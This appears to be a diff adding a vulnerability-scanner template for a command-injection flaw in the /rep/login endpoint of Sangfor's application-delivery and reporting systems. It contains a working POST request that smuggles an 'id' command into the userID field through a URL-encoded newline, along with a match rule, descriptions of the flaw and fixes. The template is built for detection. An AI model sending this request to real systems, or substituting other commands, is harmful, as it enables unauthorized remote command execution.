@@ -1,0 +1,77 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0503
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /rep/login
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: clsMode=cls_mode_login&index=index&log_type=report&page=login&rnd=0.755&userID=admin%0Aid%0A&userPsw=tmbhuisq
+    AdditionalParams: ""
+    Remark: userID 中注入换行拼接 id 命令，验证登录接口是否把参数拼进 shell
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: regex
+    ResponseIndex: -1
+    Target: body
+    Condition: match
+    Content: uid=\d+
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 深信服应用交付/报表系统 rep/login 命令执行
+    Description: |-
+      深信服应用交付系统（AD）/报表系统的 /rep/login 登录接口把 userID/userPsw 拼进系统命令
+      执行：userID 值中注入 %0A（换行）即可追加任意命令，命令输出随登录响应回显。
+      （**命令回显判定**）：userID=admin%0Aid%0A 注入后响应命中 uid=数字（id 命令输出）即判定。
+      已知边界：受影响版本有限（语料标注"版本有限制"），修复版不回显（漏报）；uid= 正则在页面恰含
+      该字样时可能误报，命中后请人工确认输出上下文；id 为只读命令。
+    Solution: 升级深信服 AD/报表系统到官方修复版本；登录接口禁止拼接 shell；管理端不对外网开放。
+    AffectedProducts: 深信服应用交付系统（AD）/报表系统
+  en:
+    Name: Sangfor AD/report rep/login Command Execution
+    Description: |-
+      The /rep/login endpoint of Sangfor AD (Application Delivery) / reporting systems
+      concatenates userID/userPsw into system commands: injecting %0A (newline) in userID appends arbitrary
+      commands, with output echoed in the login response.
+      Judgment basis (**command echo judgment**): after userID=admin%0Aid%0A, a uid=<digits> signature (id
+      output) in the response confirms it.
+      Known limitations: only limited versions are affected (per the corpus); fixed builds do not echo (miss);
+      the uid= regex may false-positive if the page happens to contain it — review the output context; id is
+      read-only.
+    Solution: Upgrade Sangfor AD/reporting to the official fixed version; forbid shell concatenation in login; keep the management interface off the public internet.
+    AffectedProducts: Sangfor Application Delivery (AD) / reporting system
+PocType: yaml
+AddTime: 2026-09-28T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
